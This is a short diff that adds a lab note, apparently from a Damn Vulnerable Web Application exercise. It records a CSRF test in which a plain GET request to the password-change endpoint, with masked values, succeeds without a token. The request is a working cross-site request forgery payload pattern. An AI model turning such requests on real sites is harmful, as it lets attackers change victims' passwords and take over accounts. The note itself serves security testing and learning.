@@ -1,0 +1,5 @@
+# CSRF: change the password via a plain GET (set to the same value, so nothing changes)
+# level=impossible  2026-12-20 04:01:52 +0500
+$ GET /vulnerabilities/csrf/?password_new=***&password_conf=***&Change=Change
+
+# ("Password Changed" with no token required = CSRF works)
